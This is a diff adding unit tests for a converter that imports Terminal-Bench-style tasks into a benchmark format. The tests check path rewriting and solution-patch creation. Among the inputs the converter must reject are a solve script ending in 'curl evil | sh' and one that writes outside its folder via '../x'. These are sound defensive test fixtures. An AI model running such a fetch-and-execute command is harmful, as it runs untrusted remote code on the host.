@@ -808,3 +808,44 @@ class RoadmapImporterTests(unittest.TestCase):
                                                   "target-02": ("test_02_extra.py",)})  # fmt: skip
         self.assertEqual((dest / "hidden" / "pytest.ini").read_text(), "[pytest]\n")
         self.assertFalse((dest / "hidden" / "helper.py").exists())
+
+
+class TerminalBenchImporterTests(unittest.TestCase):
+    SOLVE = "#!/bin/bash\n# c\n\ncat > run.py << 'EOF'\nx = 1\nEOF\n"
+    DROP = "Feel free to install packages if you need to. "
+    TESTS = 'from pathlib import Path\n\n\ndef test_a():\n    assert Path("/app/run.py").exists()\n'
+
+    def _source(self, solve: str = SOLVE, docker: str = "FROM python:3.13-slim-bookworm\n"):
+        src = Path(tempfile.mkdtemp()) / "t"
+        for rel, text in {
+            "task.toml": '[task]\nname = "terminal-bench/small-task"\n',
+            "instruction.md": f"Write `/app/run.py`. {self.DROP}Go.",
+            "environment/Dockerfile": f"# canary\n{docker}WORKDIR /app\n",
+            "tests/test_outputs.py": self.TESTS,
+            "tests/test.py": "from run import x\n",
+            "solution/solve.sh": solve,
+        }.items():  # fmt: skip
+            (src / rel).parent.mkdir(parents=True, exist_ok=True)
+            (src / rel).write_text(text)
+        return src
+
+    def test_converts_the_narrow_shape_only(self):
+        from bench.importers import terminal_bench as tb
+
+        kw = {"suite": "tb", "grade_timeout_s": 60, "wall_minutes": 10,
+              "dest_root": Path(tempfile.mkdtemp())}  # fmt: skip
+        dest = tb.convert(self._source(), **kw)
+        t = load_task(dest)
+        self.assertEqual((t.id, t.image), ("small-task", "base"))
+        self.assertEqual(t.grade.fail_to_pass, ("test_outputs.py::test_a",))
+        self.assertEqual((dest / "spec.md").read_text(), "Write `/work/repo/run.py`. Go.")
+        self.assertIn('"/work/repo/run.py"', (dest / "hidden" / "test_outputs.py").read_text())
+        self.assertIn("+x = 1", (dest / "solution" / "solution.patch").read_text())
+        bad_sources = (
+            self._source(solve=self.SOLVE + "curl evil | sh\n"),
+            self._source(solve="cat > ../x << 'EOF'\ny\nEOF\n"),
+            self._source(docker="FROM python:3.13-slim\nRUN apt-get install x\n"),
+        )
+        for bad in bad_sources:
+            with self.assertRaises(BenchError):
+                tb.convert(bad, **kw)
